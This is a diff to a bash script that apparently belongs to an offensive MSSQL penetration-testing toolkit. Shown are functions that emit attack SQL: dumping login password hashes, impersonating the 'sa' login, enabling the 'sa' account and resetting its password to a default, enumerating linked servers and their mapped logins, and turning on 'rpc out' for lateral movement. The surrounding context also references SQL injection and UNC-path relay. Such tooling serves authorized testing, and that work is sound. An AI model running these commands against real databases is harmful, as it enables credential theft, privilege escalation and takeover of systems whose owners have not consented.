@@ -9,6 +9,7 @@ get_mssql_commands() {
     echo 'Select top 3 * from msdb.dbo.sysusers;'
     echo 'SELECT name, password_hash FROM sys.sql_logins;'
     echo 'SELECT USER_NAME();'
+    echo "EXEC sp_linkedservers;"
     get_mssql_injection
     get_mssql_impersonation
     get_mssql_read_files
@@ -512,8 +513,8 @@ get_mssql_injection() {
 
 get_mssql_impersonation() {
 
-    if [[ -z "$target_username" ]]; then
-        target_username="sa"
+    if [[ -z "$impersonate_username" ]]; then
+        impersonate_username="sa"
     fi
     if [[ -z "$impersonation_type" ]]; then
         impersonation_type="login"
@@ -521,7 +522,7 @@ get_mssql_impersonation() {
     if [[ "$impersonation_type" == "login" ]]; then
         echo "Select distinct b.name from sys.server_permissions a inner join sys.server_principals b on a.grantor_principal_id = b.principal_id where a.permission_name = 'IMPERSONATE';"
         echo 'select system_user;'
-        echo "execute as login = '$target_username';"
+        echo "execute as login = '$impersonate_username';"
         echo 'select system_user;'
     elif [[ "$impersonation_type" == "user" ]]; then
         echo 'Select user_name();'
@@ -673,6 +674,7 @@ get_sql_exe_command() {
     local sql_cmd="$3"
     sql_cmd=$(minimize_script "$sql_cmd")
     sql_cmd=$(escape_double_quotes "$sql_cmd")
+    sql_cmd=$(trim "$sql_cmd")
     echo ".\SQL.exe $server $database --% \"$sql_cmd\""
 }
 
@@ -714,4 +716,47 @@ perform_mssql_unc_path_injection_relay() {
     local sql_cmd=$(get_mssql_unc_path_injection)
     target_ip="$original_ip"
     run_impacket_mssqlclient
+}
+
+change_sa_password_mssql() {
+
+    if [[ -z $sa_password ]]; then
+        sa_password="Password123!"
+        echo "Using default SA password: $sa_password"
+    fi
+    echo "ALTER LOGIN [sa] ENABLE;
+ALTER LOGIN [sa] WITH PASSWORD = N'$sa_password';"
+
+}
+
+get_linkedservers_allowed_users() {
+
+echo "SELECT 
+    s.name AS LinkedServer,
+    s.data_source AS RemoteHost,
+    COALESCE(p.name, 'ALL UNMAPPED LOGINS (Default)') AS AllowedLocalLogin,
+    p.type_desc AS LocalLoginType,
+    l.uses_self_credential AS UsesOwnCredentials,
+    l.remote_name AS MappedRemoteLogin
+FROM sys.linked_logins l
+INNER JOIN sys.servers s 
+    ON l.server_id = s.server_id
+LEFT JOIN sys.server_principals p 
+    ON l.local_principal_id = p.principal_id
+WHERE s.is_linked = 1
+ORDER BY s.name, AllowedLocalLogin;"
+
+
+}
+
+get_enable_rpc_linkedserver() {
+    if [[ -z $target_sql_linked_server ]]; then
+        echo "No target SQL linked server specified."
+        return 1
+    fi
+    echo "
+EXEC master.dbo.sp_serveroption
+    @server = N'$target_sql_linked_server',
+    @optname = N'rpc out', 
+    @optvalue = N'true';"
 }
